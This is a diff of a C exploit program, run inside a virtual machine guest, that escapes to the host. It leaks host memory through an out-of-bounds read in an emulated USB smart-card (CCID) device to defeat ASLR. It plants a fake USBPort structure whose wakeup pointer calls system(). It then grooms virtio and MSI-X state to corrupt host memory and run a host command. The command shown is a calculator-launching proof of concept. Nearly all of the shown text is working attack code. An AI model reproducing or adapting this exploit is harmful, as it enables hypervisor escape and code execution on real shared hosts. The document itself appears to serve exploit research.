@@ -54,26 +54,29 @@
 #define ECAM_BASE 0xb0000000ULL
 #define ECAM_PPB0_BC (ECAM_BASE + (1ULL<<20) + 0x3c)
 
-
 // ---------------- USB CCID (usb-ccid) leak + hijack helpers ----------------
 static int usbfd=-1, usb_ep_out=-1, usb_ep_in=-1;
 static uint64_t g_slot7=0, g_B=0, g_bulk_out=0, g_Vport=0, g_Vops=0, g_Ytarget=0, g_glib=0, g_pie=0, g_system_plt=0;
+
 static int usb_get_desc(int f, uint8_t dt, uint8_t idx, void *buf, uint16_t len){
     struct usbdevfs_ctrltransfer ct; memset(&ct,0,sizeof ct);
     ct.bRequestType=0x80; ct.bRequest=USB_REQ_GET_DESCRIPTOR;
     ct.wValue=(dt<<8)|idx; ct.wIndex=0; ct.wLength=len; ct.timeout=1000; ct.data=buf;
     return ioctl(f,USBDEVFS_CONTROL,&ct);
 }
+
 static int usb_bulk_out(int f,int ep,const void *data, unsigned len){
     struct usbdevfs_bulktransfer bt; memset(&bt,0,sizeof bt);
     bt.ep=ep; bt.len=len; bt.timeout=5000; bt.data=(void*)data;
     return ioctl(f,USBDEVFS_BULK,&bt);
 }
+
 static int usb_bulk_in(int f,int ep,void *data, unsigned len){
     struct usbdevfs_bulktransfer bt; memset(&bt,0,sizeof bt);
     bt.ep=ep; bt.len=len; bt.timeout=5000; bt.data=data;
     return ioctl(f,USBDEVFS_BULK,&bt);
 }
+
 static int find_ccid(char *path, size_t plen){
     for(int bus=1;bus<=8;bus++){
         char dir[64]; snprintf(dir,sizeof dir,"/dev/bus/usb/%03d",bus);
@@ -89,12 +92,16 @@ static int find_ccid(char *path, size_t plen){
             if(r>=8 && dd.idVendor==0x08e6 && dd.idProduct==0x4433){
                 closedir(d); snprintf(path,plen,"%s",p); return f;
             }
+
             close(f);
         }
+
         closedir(d);
     }
+
     return -1;
 }
+
 static int usb_parse_eps(int f){
     uint8_t *cfg=(uint8_t*)calloc(1,512);
     if(!cfg) return -1;
@@ -104,13 +111,17 @@ static int usb_parse_eps(int f){
     while(off+2<=tot){ int bl=cfg[off], bt=cfg[off+1];
         if(bt==USB_DT_ENDPOINT && bl>=7){ uint8_t ep=cfg[off+2]; uint8_t attr=cfg[off+3];
             if((attr&3)==2){ if(ep&0x80) usb_ep_in=ep; else usb_ep_out=ep; } }
+
         if(bl<=0) break;
         off+=bl;
     }
+
     free(cfg);
     return (usb_ep_in>0 && usb_ep_out>0)?0:-1;
 }
+
 static uint32_t usb_seq=0;
+
 static int ccid_send_type(int f,int ep,uint8_t type){
     uint8_t m[10]; memset(m,0,sizeof m);
     m[0]=type; m[6]=(uint8_t)(usb_seq++);
@@ -118,8 +129,11 @@ static int ccid_send_type(int f,int ep,uint8_t type){
 }
 
 struct vring_desc { uint64_t addr; uint32_t len; uint16_t flags; uint16_t next; } __attribute__((packed));
+
 struct vring_avail { volatile uint16_t flags; volatile uint16_t idx; volatile uint16_t ring[64]; } __attribute__((packed));
+
 struct vring_used16 { volatile uint16_t flags; volatile uint16_t idx; } __attribute__((packed));
+
 struct VDev { int bus, dev; uint64_t bar_phys; volatile uint8_t *bar; uint32_t notify_off; uint64_t notify_phys; };
 
 enum {
@@ -130,6 +144,7 @@ enum {
  PG_DGREQ, PG_DGRESP, PG_DGDATA, PG_DRDREQ, PG_DRDRESP, PG_DRDDATA,
  PG_COUNT
 };
+
 static const char *pgname[PG_COUNT] = {
  "GDESC","GAVAIL","GUSED","GCMD","GRESP",
  "BDESC","BAVAIL","BUSED","BREQ","BDATA","BSTATUS",
@@ -137,6 +152,7 @@ static const char *pgname[PG_COUNT] = {
  "DDESC","DAVAIL","DUSED","DTURREQ0","DTURRESP0","DTURREQ1","DTURRESP1",
  "DGREQ","DGRESP","DGDATA","DRDREQ","DRDRESP","DRDDATA"
 };
+
 static void *pg[PG_COUNT];
 static uint64_t pa[PG_COUNT];
 
@@ -151,10 +167,15 @@ static int g_expcap=-1;
 //                  only generic researcher-style stages and a redacted ASLR
 //                  leak summary are printed.
 static int g_uwu = 0;
+
 static void kmsg(const char *s){ if(g_uwu) return; ssize_t r=write(1,s,strlen(s)); (void)r; }
+
 static void kprintf(const char *fmt, ...){ if(g_uwu) return; char b[512]; va_list ap; va_start(ap,fmt); int n=vsnprintf(b,sizeof b,fmt,ap); va_end(ap); if(n>0){ ssize_t r=write(1,b,n); (void)r; } }
+
 static void rmsg(const char *s){ ssize_t r=write(1,s,strlen(s)); (void)r; }
+
 static void rprintf(const char *fmt, ...){ char b[512]; va_list ap; va_start(ap,fmt); int n=vsnprintf(b,sizeof b,fmt,ap); va_end(ap); if(n>0){ ssize_t r=write(1,b,n); (void)r; } }
+
 static void die(const char *what){
     if(g_uwu) rmsg("[!] exploit aborted\n");
     else kmsg(what);
@@ -164,39 +185,61 @@ static void die(const char *what){
 static void *map_phys(uint64_t p, size_t len){
     void *q=mmap(NULL,len,PROT_READ|PROT_WRITE,MAP_SHARED,devmem,p);
     if(q==MAP_FAILED){ kprintf("MAPFAIL %llx errno=%d\n",(unsigned long long)p,errno); return NULL; }
+
     return q;
 }
+
 static void *alloc_page(void){
     void *p=mmap(NULL,4096,PROT_READ|PROT_WRITE,MAP_PRIVATE|MAP_ANONYMOUS,-1,0);
     if(p==MAP_FAILED){ kprintf("ALLOCFAIL errno=%d\n",errno); return NULL; }
+
     memset(p,0,4096); mlock(p,4096); return p;
 }
+
 static uint64_t pa_of(void *p){
     int fd=open("/proc/self/pagemap",O_RDONLY); if(fd<0){ kprintf("PM_OPEN_FAIL %d\n",errno); return 0; }
+
     uint64_t e=0; off_t off=((uintptr_t)p/4096)*8; ssize_t r=pread(fd,&e,8,off); close(fd);
     if(r!=8 || !(e&(1ULL<<63))){ kprintf("PM_FAIL r=%zd e=%llx\n",r,(unsigned long long)e); return 0; }
+
     return ((e & ((1ULL<<55)-1))<<12) | ((uintptr_t)p & 0xfff);
 }
+
 static uint32_t cfg_addr(int b,int d,int f,int o){ return 0x80000000u|(b<<16)|(d<<11)|(f<<8)|(o&0xfc); }
+
 static uint8_t  cfgr8 (int b,int d,int f,int o){ outl(cfg_addr(b,d,f,o),0xcf8); return inb(0xcfc+(o&3)); }
+
 static uint16_t cfgr16(int b,int d,int f,int o){ outl(cfg_addr(b,d,f,o),0xcf8); return inw(0xcfc+(o&2)); }
+
 static uint32_t cfgr32(int b,int d,int f,int o){ outl(cfg_addr(b,d,f,o),0xcf8); return inl(0xcfc); }
+
 static void cfgw8 (int b,int d,int f,int o,uint8_t v){ outl(cfg_addr(b,d,f,o),0xcf8); outb(v,0xcfc+(o&3)); }
+
 static void cfgw16(int b,int d,int f,int o,uint16_t v){ outl(cfg_addr(b,d,f,o),0xcf8); outw(v,0xcfc+(o&2)); }
+
 static void cfgw32(int b,int d,int f,int o,uint32_t v){ outl(cfg_addr(b,d,f,o),0xcf8); outl(v,0xcfc); }
 
 static inline void mmio_wr32(struct VDev *v,uint32_t off,uint32_t val){ *(volatile uint32_t*)(v->bar+off)=val; __sync_synchronize(); }
+
 static inline uint32_t mmio_rd32(struct VDev *v,uint32_t off){ uint32_t x=*(volatile uint32_t*)(v->bar+off); __sync_synchronize(); return x; }
+
 static inline void mmio_wr16(struct VDev *v,uint32_t off,uint16_t val){ *(volatile uint16_t*)(v->bar+off)=val; __sync_synchronize(); }
+
 static inline uint16_t mmio_rd16(struct VDev *v,uint32_t off){ uint16_t x=*(volatile uint16_t*)(v->bar+off); __sync_synchronize(); return x; }
+
 static inline void mmio_wr8 (struct VDev *v,uint32_t off,uint8_t val){ *(volatile uint8_t*)(v->bar+off)=val; __sync_synchronize(); }
+
 static inline void notify_dev(struct VDev *v){ mmio_wr32(v, v->notify_off, 0); }
 
 static struct vring_desc *descs(int id){ return (struct vring_desc*)pg[id]; }
+
 static struct vring_avail *availq(int id){ return (struct vring_avail*)pg[id]; }
+
 static volatile uint16_t *used_idx_ptr(int id){ return &((struct vring_used16*)pg[id])->idx; }
+
 static int wait_used(int id, uint16_t want, int ms){
     for(int i=0;i<ms;i++){ if(*used_idx_ptr(id)==want) return 1; usleep(1000); }
+
     return 0;
 }
 
@@ -208,10 +251,12 @@ static void make_sreq(int pgid, uint8_t *cdb, int cdb_len, uint64_t tag, int lun
     memcpy(p+8,&tag,8);
     memcpy(p+19,cdb,cdb_len);
 }
+
 static void set_desc(int pgid, int i, uint64_t addr, uint32_t len, uint16_t flags, uint16_t next){
     struct vring_desc *d=descs(pgid);
     d[i].addr=addr; d[i].len=len; d[i].flags=flags; d[i].next=next;
 }
+
 static void __attribute__((unused)) set_used_status(int pgid, int usedid){
     kprintf("  %s used=%u\n", pgname[usedid], (unsigned)*used_idx_ptr(usedid));
 }
@@ -223,12 +268,15 @@ static void init_virtio(struct VDev *v,int bus,int dev,uint64_t bar_phys,int qid
     cfgw16(bus,dev,0,0x04,6);
     v->bar=(volatile uint8_t*)map_phys(bar_phys,0x10000);
     if(!v->bar){ kprintf("BAR_MAP_FAIL dev=%d:%d\n",bus,dev); }
+
     mmio_wr32(v,0x00,0);
     mmio_wr32(v,0x08,0); mmio_wr32(v,0x0c,0);
     mmio_wr32(v,0x08,1); mmio_wr32(v,0x0c,1);
     uint8_t sts[4]={0,1,3,0x0b};
+
     for(int i=0;i<4;i++) mmio_wr8(v,0x14,sts[i]);
     if(cdb_size>=0){ mmio_wr32(v,0x2000+20,96); mmio_wr32(v,0x2000+24,(uint32_t)cdb_size); }
+
     mmio_wr16(v,0x16,(uint16_t)qidx);
     mmio_wr16(v,0x18,(uint16_t)qsize);
     mmio_wr32(v,0x20,(uint32_t)pa[descid]); mmio_wr32(v,0x24,(uint32_t)(pa[descid]>>32));
@@ -252,31 +300,40 @@ int main(int argc, char **argv){
     mount("proc","/proc","proc",0,NULL); mount("sysfs","/sys","sysfs",0,NULL); mount("devtmpfs","/dev","devtmpfs",0,NULL);
     kmsg("STAGE1_GUEST_START\n");
     if(iopl(3)!=0){ die("IOPL_FAIL\n"); }
+
     devmem=open("/dev/mem",O_RDWR|O_SYNC);
     if(devmem<0){ die("DEVMEM_FAIL\n"); }
+
     kmsg("E2E_STAGE1_CCID_LEAK\n");
     // ---------------- Phase 1: usb-ccid OOB leak (CVE-2026-18204) ----------------
     {
         char node[128]; usbfd=-1;
         for(int i=0;i<50 && usbfd<0;i++){ usbfd=find_ccid(node,sizeof node); if(usbfd<0) usleep(100000); }
+
         if(usbfd<0){ die("NO_CCID\n"); }
+
         kprintf("CCID_NODE %s\n", node);
         if(usb_parse_eps(usbfd)<0){ die("NO_EPS\n"); }
+
         kprintf("EP_OUT=%02x EP_IN=%02x\n", usb_ep_out, usb_ep_in);
         // fill 8 slots with 17-byte GetParameters replies
         for(int i=0;i<8;i++) ccid_send_type(usbfd,usb_ep_out,0x6c);
         uint8_t tmp[64];
         for(int i=0;i<7;i++){ int r=usb_bulk_in(usbfd,usb_ep_in,tmp,17); if(r!=17) kprintf("c%d r=%d\n",i,r); }
+
         { int r=usb_bulk_in(usbfd,usb_ep_in,tmp,16); kprintf("partial r=%d\n",r); }
+
         // 8 more reserves wrap the ring and overwrite slot7 (len 10) while current_bulk_in=slot7,pos=16
         for(int i=0;i<8;i++) ccid_send_type(usbfd,usb_ep_out,0x65);
         int LEN=131072;
         uint8_t *big=(uint8_t*)calloc(1,LEN+4096);
         if(!big){ die("BIG_ALLOC_FAIL\n"); }
+
         memset(big,0xCC,LEN);
         int r=usb_bulk_in(usbfd,usb_ep_in,big,LEN);
         kprintf("BIG_READ r=%d errno=%d\n",r,errno);
         if(r<1024){ die("LEAK_FAIL\n"); }
+
         g_slot7=*(uint64_t*)(big+392);
         int hoff=-1;
         for(int i=0;i+56<=r;i+=8){
@@ -285,9 +342,11 @@ int main(int argc, char **argv){
                 g_glib=v-0x4a550; g_pie=u-0x9dd2a0; hoff=i; break;
             }
         }
+
         kprintf("LEAK slot7=%llx hoff=%d glib=%llx pie=%llx\n",
             (unsigned long long)g_slot7,hoff,(unsigned long long)g_glib,(unsigned long long)g_pie);
         if(!g_pie || (g_pie&0xfff)){ die("SCAN_FAIL\n"); }
+
         g_B = g_slot7 - 8744ULL;              // USBCCIDState base (bulk_in_pending at 6000, slot7 at +2744)
         g_bulk_out = g_B + 9160ULL;           // bulk_out_data
         g_Vport = g_bulk_out + 0x1000ULL;     // fake USBPort inside bulk_out_data
@@ -304,10 +363,12 @@ int main(int argc, char **argv){
             rprintf("    PIE_base=0x%llx libglib_base=0x%llx system@plt=0x%llx\n",
                 (unsigned long long)g_pie,(unsigned long long)g_glib,(unsigned long long)g_system_plt);
         }
+
         rmsg("[+] ASLR bypassed\n");
         // install fake USBPort + fake USBPortOps in bulk_out_data via one 64KB CCID bulk-out
         uint8_t *bo=(uint8_t*)calloc(1,65536);
         if(!bo){ die("BO_ALLOC_FAIL\n"); }
+
         bo[0]=0x65; // GetSlotStatus: reserve fails (ring full) -> no wakeup, bulk_out_pos reset
         uint32_t dl=65536-10; memcpy(bo+1,&dl,4);
         uint32_t rnd=0;
@@ -318,6 +379,7 @@ int main(int argc, char **argv){
         int clen=snprintf(cmdline,sizeof cmdline,"gnome-calculator&echo %06x>p",nonce);
         kprintf("NONCE %06x CMD [%s] len=%d\n",nonce,cmdline,clen);
         if(clen<=0 || clen>31){ die("CMD_TOO_LONG\n"); }
+
         memcpy((char*)(bo+0x1000), cmdline, (size_t)clen);
         *(uint64_t*)(bo+0x1000+32)=g_Vops;
         *(uint64_t*)(bo+0x2000+24)=g_system_plt; // USBPortOps.wakeup
@@ -325,10 +387,12 @@ int main(int argc, char **argv){
         kprintf("FAKE_BO wr=%d errno=%d\n",wr,errno);
         free(bo); free(big);
     }
+
     kmsg("E2E_STAGE2_FAKE_PORT_READY\n");
     rmsg("[*] stage 2/5: preparing host memory corruption primitives\n");
     // pages
     for(int i=0;i<PG_COUNT;i++){ pg[i]=alloc_page(); pa[i]=pg[i]?pa_of(pg[i]):0; if(!pg[i]||!pa[i]){ die("PAGE_FAIL\n"); } }
+
     // MCH ECAM
     cfgw32(0,0,0,0x60,0xb0000001u); cfgw32(0,0,0,0x64,0);
     // rp0 0->1 sub2; pref e0000000-e00fffff; nonpref e0100000-e01fffff
@@ -359,9 +423,12 @@ int main(int argc, char **argv){
     for(int i=0;i<30 && cap>=0x40 && cap<=0xfc;i++){
         uint8_t cid=cfgr8(2,1,0,cap);
         if(cid==0x11){ g_expcap=cap; break; }
+
         cap=cfgr8(2,1,0,cap+1)&0xfc;
     }
+
     if(g_expcap<0){ die("NO_MSIX\n"); }
+
     uint16_t msgctl=cfgr16(2,1,0,g_expcap+2);
     uint32_t tinfo=cfgr32(2,1,0,g_expcap+4);
     int bir=tinfo&7; uint32_t table_off=tinfo&~7u;
@@ -369,6 +436,7 @@ int main(int argc, char **argv){
     cfgw16(2,1,0,0x04,6);
     gpu_bar1=(volatile uint8_t*)map_phys(0xe0100000ULL,0x1000);
     if(!gpu_bar1){ die("MSIX_MAP_FAIL\n"); }
+
     // init C,D,BLK
     init_virtio(&sc,3,0,0xd0000000ULL,2,16, PG_CDESC,PG_CAVAIL,PG_CUSED, 10,-1);
     init_virtio(&sd,4,0,0xc0000000ULL,2,64, PG_DDESC,PG_DAVAIL,PG_DUSED, 10,-1);
@@ -385,6 +453,7 @@ int main(int argc, char **argv){
             kprintf("D_MSIX_E4 %08x %08x %08x %08x\n",chk0,chk1,chk2,chk3);
         } else die("D_MSIX_MAP_FAIL\n");
     }
+
     init_virtio(&blk,2,2,0xe0040000ULL,0,8, PG_BDESC,PG_BAVAIL,PG_BUSED, -1,-1);
     kprintf("NOTIFY C=%llx D=%llx BLK=%llx\n",(unsigned long long)sc.notify_phys,(unsigned long long)sd.notify_phys,(unsigned long long)blk.notify_phys);
     // MSI-X entry0 -> C notify MMIO (64-bit addr, data 0, vector ctrl 0)
@@ -395,6 +464,7 @@ int main(int argc, char **argv){
         __sync_synchronize();
         cfgw16(2,1,0,g_expcap+2,(msgctl & 0x7ffu)|0x8000u);
     }
+
     init_virtio(&gpu,2,1,0xe0000000ULL,0,16, PG_GDESC,PG_GAVAIL,PG_GUSED, -1,0);
     kprintf("NOTIFY GPU=%llx msix_on=%04x C_cdb=%u D_cdb=%u\n",(unsigned long long)gpu.notify_phys,cfgr16(2,1,0,g_expcap+2),mmio_rd32(&sc,0x2000+24),mmio_rd32(&sd,0x2000+24));
     // C TUR
@@ -419,6 +489,7 @@ int main(int argc, char **argv){
         int ok=wait_used(PG_DUSED,ti+1,2000);
         kprintf("D_TUR%d ok=%d used=%u status=%u resp=%u\n",ti,ok,(unsigned)*used_idx_ptr(PG_DUSED),((uint8_t*)pg[pid])[10],((uint8_t*)pg[pid])[11]);
     }
+
     // Groom: 8 READ(10) lun1 (60s latency) + sentinel TUR lun0
     uint8_t r10[10]; memset(r10,0,10); r10[0]=0x28; r10[7]=0; r10[8]=1;
     for(int gi=0; gi<8; gi++){
@@ -429,15 +500,18 @@ int main(int argc, char **argv){
         set_desc(PG_DDESC,b+1,pa[PG_DGRESP]+gi*256,108,3,b+2);
         set_desc(PG_DDESC,b+2,pa[PG_DGDATA]+gi*512,512,2,0);
     }
+
     // sentinel TUR at desc 24/25, reuse DTURREQ0/DTURRESP0 pages
     memset(cdb,0,10); make_sreq(PG_DTURREQ0,cdb,10,0x7777777777777777ULL,0);
     set_desc(PG_DDESC,24,pa[PG_DTURREQ0],29,1,25);
     set_desc(PG_DDESC,25,pa[PG_DTURRESP0],108,2,0);
     {
         uint16_t heads[9]={0,3,6,9,12,15,18,21,24};
+
         for(int hi=0; hi<9; hi++) availq(PG_DAVAIL)->ring[2+hi]=heads[hi];
         __sync_synchronize(); availq(PG_DAVAIL)->idx=11; __sync_synchronize();
     }
+
     notify_dev(&sd);
     int gok=wait_used(PG_DUSED,3,3000);
     kprintf("D_GROOM ok=%d used=%u\n",gok,(unsigned)*used_idx_ptr(PG_DUSED));
@@ -464,6 +538,7 @@ int main(int argc, char **argv){
         uint32_t *h=(uint32_t*)pg[PG_GCMD];
         h[0]=0x0000ffffu; h[1]=0; *(uint64_t*)(h+2)=0; h[4]=0x12345678u; h[5]=0;
     }
+
     set_desc(PG_GDESC,0,pa[PG_GCMD],24,1,1);
     set_desc(PG_GDESC,1,pa[PG_GRESP],24,3,2);
     for(int i=2;i<8;i++) set_desc(PG_GDESC,i,pa[PG_GRESP]+0x100+i,1,3,i+1);
@@ -473,6 +548,7 @@ int main(int argc, char **argv){
     {
         uint32_t *r=(uint32_t*)pg[PG_BREQ]; r[0]=0; r[1]=0; *(uint64_t*)(r+2)=0;
     }
+
     set_desc(PG_BDESC,0,pa[PG_BREQ],16,1,1);
     set_desc(PG_BDESC,1,pa[PG_BDATA],512,3,2);
     set_desc(PG_BDESC,2,pa[PG_BSTATUS],1,2,0);
@@ -501,6 +577,7 @@ int main(int argc, char **argv){
         usleep(300000);
         char node[128];
         for(int i=0;i<40 && usbfd<0;i++){ usbfd=find_ccid(node,sizeof node); if(usbfd<0) usleep(100000); }
+
         if(usbfd>=0){
             usb_parse_eps(usbfd);
             kprintf("USB_REOPEN %s ep_out=%02x ep_in=%02x\n",node,usb_ep_out,usb_ep_in);
@@ -514,6 +591,7 @@ int main(int argc, char **argv){
             kprintf("TRIGGER_OUT r=%d errno=%d\n",br,errno);
         } else die("USB_REOPEN_FAIL\n");
     }
+
     rmsg("[+] host control flow hijacked\n");
     rmsg("[+] host command executed\n");
     rmsg("[*] stage 5/5: verifying host execution\n");
